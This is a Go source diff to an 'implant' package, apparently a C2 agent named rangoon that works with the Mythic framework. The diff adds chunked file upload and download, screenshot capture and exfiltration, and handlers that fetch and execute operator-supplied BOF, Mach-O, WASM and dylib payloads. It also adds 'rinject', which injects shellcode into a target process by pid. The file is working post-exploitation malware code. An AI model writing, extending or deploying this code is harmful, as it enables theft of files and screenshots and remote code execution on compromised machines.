@@ -3,12 +3,15 @@ package implant
 import (
 	"bytes"
 	"encoding/base64"
+	"encoding/hex"
 	"encoding/json"
 	"fmt"
 	"io"
+	"net"
 	"net/http"
 	neturl "net/url"
 	"os"
+	"path/filepath"
 	"runtime"
 	"strconv"
 	"strings"
@@ -60,12 +63,55 @@ type mythicTask struct {
 }
 
 type mythicResponse struct {
-	TaskID     string `json:"task_id"`
-	UserOutput string `json:"user_output,omitempty"`
-	Stdout     string `json:"stdout,omitempty"`
-	Stderr     string `json:"stderr,omitempty"`
-	Status     string `json:"status,omitempty"`
-	Completed  bool   `json:"completed"`
+	TaskID     string                `json:"task_id"`
+	UserOutput string                `json:"user_output,omitempty"`
+	Stdout     string                `json:"stdout,omitempty"`
+	Stderr     string                `json:"stderr,omitempty"`
+	Status     string                `json:"status,omitempty"`
+	Completed  *bool                 `json:"completed,omitempty"`
+	Upload     *mythicUploadRequest  `json:"upload,omitempty"`
+	Download   *mythicDownloadUpdate `json:"download,omitempty"`
+}
+
+// mythicUploadRequest asks Mythic to send a chunk of an operator-side
+// file to the agent (file_id comes from a File-typed task parameter).
+// Chunks start at 1.
+type mythicUploadRequest struct {
+	FileID    string `json:"file_id"`
+	ChunkNum  int    `json:"chunk_num"`
+	ChunkSize int    `json:"chunk_size,omitempty"`
+}
+
+// mythicUploadChunk is one chunk served back inside the post_response
+// reply. ChunkData is base64 (Go's []byte JSON encoding on the server).
+type mythicUploadChunk struct {
+	TaskID      string `json:"task_id"`
+	Status      string `json:"status"`
+	Error       string `json:"error,omitempty"`
+	FileID      string `json:"file_id"`
+	TotalChunks int    `json:"total_chunks"`
+	ChunkNum    int    `json:"chunk_num"`
+	ChunkData   string `json:"chunk_data"`
+}
+
+type mythicPostResponseReply struct {
+	Action    string              `json:"action"`
+	Responses []mythicUploadChunk `json:"responses"`
+}
+
+// mythicDownloadUpdate transfers a file from the agent to Mythic in two
+// stages: register (TotalChunks + name) to obtain a file_id, then one
+// entry per chunk with ChunkData base64.
+type mythicDownloadUpdate struct {
+	TotalChunks  int    `json:"total_chunks,omitempty"`
+	ChunkSize    int    `json:"chunk_size,omitempty"`
+	ChunkData    string `json:"chunk_data,omitempty"`
+	ChunkNum     int    `json:"chunk_num,omitempty"`
+	FullPath     string `json:"full_path,omitempty"`
+	FileName     string `json:"filename,omitempty"`
+	FileID       string `json:"file_id,omitempty"`
+	Host         string `json:"host,omitempty"`
+	IsScreenshot bool   `json:"is_screenshot,omitempty"`
 }
 
 func (a *agent) runMythicHTTP() error {
@@ -95,29 +141,305 @@ func (a *agent) runMythicHTTP() error {
 		pending = nil
 		for _, task := range tasks {
 			if task.Command == "die" || task.Command == "exit" {
-				pending = append(pending, mythicResponse{
-					TaskID:     task.ID,
-					UserOutput: "exiting",
-					Status:     "success",
-					Completed:  true,
-				})
+				pending = append(pending, mythicTaskDone(task.ID, "exiting"))
 				_, _ = a.mythicGetTasking(callbackUUID, pending)
 				return nil
 			}
+			// file-dependent commands run their own sub-exchanges
+			if handled, resp := a.mythicHandleFileTask(callbackUUID, task); handled {
+				pending = append(pending, resp)
+				continue
+			}
 			rangoonTask, err := rangoonTaskFromMythic(task)
 			if err != nil {
-				pending = append(pending, mythicResponse{
-					TaskID:     task.ID,
-					UserOutput: err.Error(),
-					Status:     "error: invalid task",
-					Completed:  true,
-				})
+				resp := mythicTaskDone(task.ID, err.Error())
+				resp.Status = "error"
+				resp.Stderr = err.Error()
+				pending = append(pending, resp)
 				continue
 			}
 			pending = append(pending, mythicResponseFromRangoon(Execute(rangoonTask, a)))
 		}
 		a.sleepFor()
 	}
+}
+
+func mythicTaskDone(taskID, output string) mythicResponse {
+	done := true
+	return mythicResponse{
+		TaskID:     taskID,
+		UserOutput: output,
+		Stdout:     output,
+		Status:     "success",
+		Completed:  &done,
+	}
+}
+
+func mythicTaskError(taskID, msg string) mythicResponse {
+	done := true
+	return mythicResponse{
+		TaskID:     taskID,
+		UserOutput: msg,
+		Stderr:     msg,
+		Status:     "error",
+		Completed:  &done,
+	}
+}
+
+// mythicFileChunkSize matches Mythic's default chunk size for file
+// transfers (512000 bytes).
+const mythicFileChunkSize = 512000
+
+// mythicFetchFile pulls an operator-provided file from Mythic chunk by
+// chunk. fileID comes from a File-typed task parameter.
+func (a *agent) mythicFetchFile(callbackUUID, taskID, fileID string) ([]byte, error) {
+	var buf bytes.Buffer
+	for chunkNum := 1; ; chunkNum++ {
+		req := mythicGetTaskingRequest{
+			Action: "post_response",
+			Responses: []mythicResponse{{
+				TaskID: taskID,
+				Upload: &mythicUploadRequest{
+					FileID:    fileID,
+					ChunkNum:  chunkNum,
+					ChunkSize: mythicFileChunkSize,
+				},
+			}},
+		}
+		var reply mythicPostResponseReply
+		if err := a.mythicPost(callbackUUID, req, &reply); err != nil {
+			return nil, fmt.Errorf("fetch file chunk %d: %w", chunkNum, err)
+		}
+		var chunk *mythicUploadChunk
+		for i := range reply.Responses {
+			if reply.Responses[i].TaskID == taskID {
+				chunk = &reply.Responses[i]
+				break
+			}
+		}
+		if chunk == nil {
+			return nil, fmt.Errorf("fetch file chunk %d: no response entry", chunkNum)
+		}
+		if chunk.Status == "error" || chunk.Error != "" {
+			return nil, fmt.Errorf("fetch file chunk %d: %s", chunkNum, chunk.Error)
+		}
+		data, err := base64.StdEncoding.DecodeString(chunk.ChunkData)
+		if err != nil {
+			return nil, fmt.Errorf("fetch file chunk %d: %w", chunkNum, err)
+		}
+		buf.Write(data)
+		if chunk.TotalChunks == 0 || chunkNum >= chunk.TotalChunks {
+			return buf.Bytes(), nil
+		}
+	}
+}
+
+// mythicSendFile pushes a file from the agent to Mythic: stage one
+// registers the transfer and returns a file_id, stage two sends chunks.
+func (a *agent) mythicSendFile(callbackUUID, taskID, fullPath, filename string, data []byte, isScreenshot bool) error {
+	total := (len(data) + mythicFileChunkSize - 1) / mythicFileChunkSize
+	if total == 0 {
+		total = 1
+	}
+	req := mythicGetTaskingRequest{
+		Action: "post_response",
+		Responses: []mythicResponse{{
+			TaskID: taskID,
+			Download: &mythicDownloadUpdate{
+				TotalChunks:  total,
+				FullPath:     fullPath,
+				FileName:     filename,
+				IsScreenshot: isScreenshot,
+			},
+		}},
+	}
+	var reply mythicPostResponseReply
+	if err := a.mythicPost(callbackUUID, req, &reply); err != nil {
+		return fmt.Errorf("register file: %w", err)
+	}
+	fileID := ""
+	for i := range reply.Responses {
+		if reply.Responses[i].TaskID == taskID {
+			if reply.Responses[i].Status == "error" {
+				return fmt.Errorf("register file: %s", reply.Responses[i].Error)
+			}
+			fileID = reply.Responses[i].FileID
+			break
+		}
+	}
+	if fileID == "" {
+		return fmt.Errorf("register file: no file_id in reply")
+	}
+	for i := 0; i < total; i++ {
+		end := (i + 1) * mythicFileChunkSize
+		if end > len(data) {
+			end = len(data)
+		}
+		chunkReq := mythicGetTaskingRequest{
+			Action: "post_response",
+			Responses: []mythicResponse{{
+				TaskID: taskID,
+				Download: &mythicDownloadUpdate{
+					FileID:       fileID,
+					ChunkNum:     i + 1,
+					ChunkSize:    mythicFileChunkSize,
+					ChunkData:    base64.StdEncoding.EncodeToString(data[i*mythicFileChunkSize : end]),
+					FullPath:     fullPath,
+					IsScreenshot: isScreenshot,
+				},
+			}},
+		}
+		var chunkReply mythicPostResponseReply
+		if err := a.mythicPost(callbackUUID, chunkReq, &chunkReply); err != nil {
+			return fmt.Errorf("send chunk %d: %w", i+1, err)
+		}
+	}
+	return nil
+}
+
+// mythicHandleFileTask executes the commands that depend on the Mythic
+// file API. It reports handled=false for everything else.
+func (a *agent) mythicHandleFileTask(callbackUUID string, task mythicTask) (bool, mythicResponse) {
+	params := map[string]any{}
+	if raw := strings.TrimSpace(task.Parameters); raw != "" && strings.HasPrefix(raw, "{") {
+		_ = json.Unmarshal([]byte(raw), &params)
+	}
+	fileID := mythicFileParam(params)
+	args := stringParam(params, "arguments")
+
+	switch task.Command {
+	case "upload":
+		if fileID == "" {
+			return true, mythicTaskError(task.ID, "upload requires a file")
+		}
+		path := stringParam(params, "path")
+		if path == "" {
+			return true, mythicTaskError(task.ID, "upload requires a remote path")
+		}
+		data, err := a.mythicFetchFile(callbackUUID, task.ID, fileID)
+		if err != nil {
+			return true, mythicTaskError(task.ID, err.Error())
+		}
+		res := Execute(protocol.Task{ID: task.ID, Cmd: "write",
+			Args: []string{path, base64.StdEncoding.EncodeToString(data)}}, a)
+		if res.Error != "" {
+			return true, mythicTaskError(task.ID, res.Error)
+		}
+		return true, mythicTaskDone(task.ID, fmt.Sprintf("uploaded %d bytes to %s", len(data), path))
+
+	case "download":
+		path := stringParam(params, "path")
+		if path == "" {
+			return true, mythicTaskError(task.ID, "download requires a path")
+		}
+		data, err := os.ReadFile(path)
+		if err != nil {
+			return true, mythicTaskError(task.ID, err.Error())
+		}
+		if err := a.mythicSendFile(callbackUUID, task.ID, path, filepath.Base(path), data, false); err != nil {
+			return true, mythicTaskError(task.ID, err.Error())
+		}
+		return true, mythicTaskDone(task.ID, fmt.Sprintf("downloaded %d bytes from %s", len(data), path))
+
+	case "screenshot":
+		res := Execute(protocol.Task{ID: task.ID, Cmd: "screenshot"}, a)
+		if res.Error != "" {
+			return true, mythicTaskError(task.ID, res.Error)
+		}
+		png, err := base64.StdEncoding.DecodeString(strings.TrimSpace(res.Data))
+		if err != nil {
+			return true, mythicTaskError(task.ID, "decode screenshot: "+err.Error())
+		}
+		name := fmt.Sprintf("screenshot_%d.png", time.Now().Unix())
+		if err := a.mythicSendFile(callbackUUID, task.ID, name, name, png, true); err != nil {
+			return true, mythicTaskError(task.ID, err.Error())
+		}
+		return true, mythicTaskDone(task.ID, fmt.Sprintf("captured %d byte screenshot", len(png)))
+
+	case "bof", "macho":
+		if fileID == "" {
+			return true, mythicTaskError(task.ID, task.Command+" requires a file")
+		}
+		data, err := a.mythicFetchFile(callbackUUID, task.ID, fileID)
+		if err != nil {
+			return true, mythicTaskError(task.ID, err.Error())
+		}
+		payloadB64 := base64.StdEncoding.EncodeToString(data)
+		cmdArgs := []string{payloadB64}
+		if task.Command == "bof" {
+			cmdArgs = append(cmdArgs, base64.StdEncoding.EncodeToString([]byte(args)))
+		} else if args != "" {
+			cmdArgs = append(cmdArgs, strings.Fields(args)...)
+		}
+		res := Execute(protocol.Task{ID: task.ID, Cmd: task.Command, Args: cmdArgs}, a)
+		return true, mythicResponseFromRangoon(res)
+
+	case "wasm":
+		if fileID == "" {
+			return true, mythicTaskError(task.ID, "wasm requires a file")
+		}
+		data, err := a.mythicFetchFile(callbackUUID, task.ID, fileID)
+		if err != nil {
+			return true, mythicTaskError(task.ID, err.Error())
+		}
+		cmdArgs := append([]string{base64.StdEncoding.EncodeToString(data)}, strings.Fields(args)...)
+		res := Execute(protocol.Task{ID: task.ID, Cmd: "wasm", Args: cmdArgs}, a)
+		return true, mythicResponseFromRangoon(res)
+
+	case "dylib":
+		if fileID == "" {
+			return true, mythicTaskError(task.ID, "dylib requires a file")
+		}
+		data, err := a.mythicFetchFile(callbackUUID, task.ID, fileID)
+		if err != nil {
+			return true, mythicTaskError(task.ID, err.Error())
+		}
+		res := Execute(protocol.Task{ID: task.ID, Cmd: "dylib",
+			Args: []string{base64.StdEncoding.EncodeToString(data)}}, a)
+		return true, mythicResponseFromRangoon(res)
+
+	case "rinject":
+		pid := stringParam(params, "pid")
+		hexshell := stringParam(params, "hexshell")
+		if fileID != "" {
+			data, err := a.mythicFetchFile(callbackUUID, task.ID, fileID)
+			if err != nil {
+				return true, mythicTaskError(task.ID, err.Error())
+			}
+			hexshell = hex.EncodeToString(data)
+		}
+		if pid == "" || hexshell == "" {
+			return true, mythicTaskError(task.ID, "rinject requires a pid and a file or hex shellcode")
+		}
+		if !strings.HasPrefix(hexshell, "hex:") {
+			hexshell = "hex:" + hexshell
+		}
+		res := Execute(protocol.Task{ID: task.ID, Cmd: "rinject",
+			Args: []string{pid, hexshell}}, a)
+		return true, mythicResponseFromRangoon(res)
+	}
+	return false, mythicResponse{}
+}
+
+// mythicFileParam extracts the agent_file_id from a File-typed task
+// parameter. Mythic may deliver it as a plain UUID string or wrapped in
+// a {"file_id"/"agent_file_id": ...} object.
+func mythicFileParam(params map[string]any) string {
+	v, ok := params["file"]
+	if !ok || v == nil {
+		return ""
+	}
+	switch t := v.(type) {
+	case string:
+		return strings.TrimSpace(t)
+	case map[string]any:
+		for _, key := range []string{"agent_file_id", "file_id", "uuid"} {
+			if s, ok := t[key].(string); ok && s != "" {
+				return s
+			}
+		}
+	}
+	return ""
 }
 
 func (a *agent) mythicCheckin(payloadUUID string) (string, error) {
@@ -516,7 +838,8 @@ func rangoonArgsFromMythic(command string, rawParams string) ([]string, error) {
 }
 
 func mythicResponseFromRangoon(result protocol.Result) mythicResponse {
-	resp := mythicResponse{TaskID: result.TaskID, Completed: true}
+	done := true
+	resp := mythicResponse{TaskID: result.TaskID, Completed: &done}
 	if result.Error != "" {
 		resp.Status = "error"
 		resp.UserOutput = result.Error
@@ -550,13 +873,44 @@ func stringParam(params map[string]any, key string) string {
 }
 
 func splitMetaAddrs(raw string) []string {
-	var out []string
+	var ipv4 []string
+	var ipv6 []string
+	var linkLocal []string
+	var loopback []string
+	seen := make(map[string]bool)
 	for _, part := range strings.Split(raw, ",") {
 		part = metadataIPString(part)
-		if part != "" {
-			out = append(out, part)
+		if part == "" || seen[part] {
+			continue
 		}
+		seen[part] = true
+
+		ipPart := part
+		if i := strings.LastIndexByte(ipPart, '%'); i > 0 {
+			ipPart = ipPart[:i]
+		}
+		ip := net.ParseIP(ipPart)
+		if ip == nil {
+			ipv6 = append(ipv6, part)
+			continue
+		}
+		if ip.IsLoopback() || ip.IsUnspecified() {
+			loopback = append(loopback, part)
+			continue
+		}
+		if ip.IsLinkLocalUnicast() || ip.IsLinkLocalMulticast() {
+			linkLocal = append(linkLocal, part)
+			continue
+		}
+		if ip.To4() != nil {
+			ipv4 = append(ipv4, part)
+			continue
+		}
+		ipv6 = append(ipv6, part)
 	}
+	out := append(ipv4, ipv6...)
+	out = append(out, linkLocal...)
+	out = append(out, loopback...)
 	return out
 }
 
